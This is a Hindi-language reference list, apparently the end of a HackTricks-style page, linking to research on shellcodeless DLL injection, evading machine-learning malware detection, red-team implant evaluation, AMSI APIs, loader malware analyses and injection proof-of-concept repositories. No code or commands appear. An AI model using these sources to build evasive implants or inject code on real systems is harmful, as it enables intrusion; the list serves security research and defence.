+- [47] [DLLParty — शेलकोड-रहित DLL इंजेक्शन के लिए थ्रेड पूल के आंतरिक कामकाज का दुरुपयोग](https://medium.com/@persic.eno/dllparty-abusing-thread-pool-internals-for-shellcodeless-dll-injection-7c84106f7745)
+- [48] [EMBER2024 बेंचमार्क डेटासेट और thrember टूलिंग](https://github.com/FutureComputing4AI/EMBER2024)
+- [49] [रेड टीम इम्प्लांट का मूल्यांकन करने के लिए EMBER2024 का उपयोग](https://mez0.cc/posts/evaluating-implants-with-ember/)
+- [50] [MSec Operations – मशीन लर्निंग-आधारित पहचान से बचना](https://msecops.de/blog/posts/ml-evasion/)
+- [51] [Kaspersky Securelist – NetamLoader XAML-आधारित .NET लोडिंग फ़्रेमवर्क](https://securelist.com/netamloader/121676)
+- [52] [Microsoft Learn – AMSI_RESULT एन्यूमरेशन](https://learn.microsoft.com/en-us/windows/win32/api/amsi/ne-amsi-amsi_result)
+- [53] [Microsoft Learn – IAntimalware::Scan मेथड](https://learn.microsoft.com/en-us/windows/win32/api/amsi/nf-amsi-iantimalware-scan)
+- [54] [Zscaler ThreatLabz - 2CLoader का तकनीकी विश्लेषण](https://zscaler.com/blogs/security-research/2cloader-new-malware-loader-delivering-vidar-and-remus)
+- [55] [tprtdll-Injection का अवलोकन और एक्सपोर्ट इन्वेंटरी](https://github.com/ivancabrera02/tprtdll-Injection/blob/main/README.md)
+- [56] [Trusted-twin सेल्फ-इंजेक्शन PoC](https://github.com/ivancabrera02/tprtdll-Injection/blob/main/trustedtwin_self.cpp)
+- [57] [Trusted-twin क्रॉस-प्रोसेस इंजेक्शन PoC](https://github.com/ivancabrera02/tprtdll-Injection/blob/main/trustedtwin_cross.cpp)
 
 {{#include ../banners/hacktricks-training.md}}
